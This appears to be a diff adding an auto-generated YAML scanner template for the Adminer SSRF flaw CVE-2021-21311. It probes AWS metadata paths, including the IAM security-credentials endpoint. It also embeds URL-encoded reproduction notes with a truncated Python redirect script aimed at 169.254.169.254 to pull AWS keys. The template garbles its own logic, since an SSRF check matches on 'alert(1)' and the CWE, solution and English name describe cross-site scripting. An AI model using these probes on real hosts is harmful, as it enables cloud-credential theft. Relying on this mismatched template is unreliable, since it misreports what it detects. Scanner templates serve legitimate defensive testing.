@@ -1,0 +1,122 @@
+Id:
+VulnIde: 'vuln-Tss-6123'
+Name: 'Adminer-SSRF漏洞 CVE-2021-21311'
+CVEId: 'CVE-2021-21311'
+PrivilegeVuln: 0
+Enabled: true
+Level: medium
+RequestConfigs:
+  - Method: GET
+    Url: '/latest/meta-data/instance-id'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+  - Method: GET
+    Url: '/latest/meta-data/iam/security-credentials/'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains
+    Content: |-
+      alert(1)
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-79'
+CvssScore: '6.5'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】Adminer-SSRF漏洞 CVE-2021-21311
+  
+  【复现要点（语料节选）】
+  %3Ch1%3EAdminer SSRF漏洞 CVE-2021-21311%3C/h1%3E
+  %3Ch2%3E漏洞描述%3C/h2%3E
+  %3Cp%3E使用管理员发送任意get请求并从内部服务器检索JSON响应的方法。可以从AWS元数据服务中提取AWS访问密钥。%3C/p%3E
+  %3Cp%3E参考链接：%3C/p%3E
+  %3Cul%3E
+  %3Cli%3E%3Ca href="https://github.com/advisories/GHSA-x5r2-hj5c-8jx6"%3Ehttps://github.com/advisories/GHSA-x5r2-hj5c-8jx6%3C/a%3E%3C/li%3E
+  %3Cli%3E%3Ca href="https://gist.github.com/bpsizemore/227141941c5075d96a34e375c63ae3bd"%3Ehttps://gist.github.com/bpsizemore/227141941c5075d96a34e375c63ae3bd%3C/a%3E%3C/li%3E
+  %3C/ul%3E
+  %3Ch2%3E漏洞复现%3C/h2%3E
+  %3Cp%3E首先，启动一个python服务器，该服务器侦听传入的连接并以301重定向响应到任意选择的主机。在此示例情况下，重定向指向AWS元数据服务：%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Ehttp://169.254.169.254/latest/meta-data/instance-id
+  %3C/pre%3E
+  %3Cp%3E然后，在Adminer中使用Elasticsearch登录模块“登录”运行python代码的服务器，这导致Adminer从包含服务器的AWS实例ID的元数据服务器打印json响应。%3C/p%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240629/1719664470488001.jpg" alt="image"%3E%3C/p%3E
+  %3Cp%3E重定向请求的python脚本：%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3E#!/usr/bin/env python
+  import SimpleHTTPServer
+  import SocketServer
+  import sys
+  import argparse
+  def redirect_handler_factory(url):
+   """
+   Returns a request handler class that redirects to supplied `url`
+   """
+   class Redir
+  
+  【判定依据】payload 原样回显于响应即判定。
+  【语料来源】xsssql（xsssql/aid-11530）
+Solution: |-
+  对所有用户可控输出按上下文转义（HTML/属性/JS 编码）；富文本走服务端白名单净化；配置 CSP。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=111530
+  https://github.com/advisories/GHSA-x5r2-hj5c-8jx6
+  https://github.com/advisories/GHSA-x5r2-hj5c-8jx6%3C/a%3E%3C/li%3E
+  https://gist.github.com/bpsizemore/227141941c5075d96a34e375c63ae3bd
+PocType: yaml
+PocNum: 2
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Adminer-SSRF漏洞 CVE-2021-21311
+    Description: |
+      【语料描述】Adminer-SSRF漏洞 CVE-2021-21311
+      
+      【复现要点（语料节选）】
+      %3Ch1%3EAdminer SSRF漏洞 CVE-2021-21311%3C/h1%3E
+      %3Ch2%3E漏洞描述%3C/h2%3E
+      %3Cp%3E使用管理员发送任意get请求并从内部服务器检索JSON响应的方法。可以从AWS元数据服务中提取AWS访问密钥。%3C/p%3E
+      %3Cp%3E参考链接：%3C/p%3E
+      %3Cul%3E
+      %3Cli%3E%3Ca href="https://github.com/advisories/GHSA-x5r2-hj5c-8jx6"%3Ehttps://github.com/advisories/GHSA-x5r2-hj5c-8jx6%3C/a%3E%3C/li%3E
+      %3Cli%3E%3Ca href="https://gist.github.com/bpsizemore/227141941c5075d96a34e375c63ae3bd"%3Ehttps://gist.github.com/bpsizemore/227141941c5075d96a34e375c63ae3bd%3C/a%3E%3C/li%3E
+      %3C/ul%3E
+      %3Ch2%3E漏洞复现%3C/h2%3E
+      %3Cp%3E首先，启动一个python服务器，该服务器侦听传入的连接并以301重定向响应到任意选择的主机。在此示例情况下，重定向指向AWS元数据服务：%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Ehttp://169.254.169.254/latest/meta-data/instance-id
+      %3C/pre%3E
+      %3Cp%3E然后，在Adminer中使用Elasticsearch登录模块“登录”运行python代码的服务器，这导致Adminer从包含服务器的AWS实例ID的元数据服务器打印json响应。%3C/p%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240629/1719664470488001.jpg" alt="image"%3E%3C/p%3E
+      %3Cp%3E重定向请求的python脚本：%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3E#!/usr/bin/env python
+      import SimpleHTTPServer
+      import SocketServer
+      import sys
+      import argparse
+      def redirect_handler_factory(url):
+       """
+       Returns a request handler class that redirects to supplied `url`
+       """
+       class Redir
+      
+      【判定依据】payload 原样回显于响应即判定。
+      【语料来源】xsssql（xsssql/aid-11530）
+    Solution: |
+      对所有用户可控输出按上下文转义（HTML/属性/JS 编码）；富文本走服务端白名单净化；配置 CSP。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Cross-Site Scripting (xsssql aid-11530)
+    Description: |
+      [Corpus] Cross-Site Scripting in the component described by the article (aid-11530). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Escape all user-controlled output by context (HTML/attribute/JS encoding); sanitize rich text with server-side allowlists; configure CSP.
+    AffectedProducts: ""
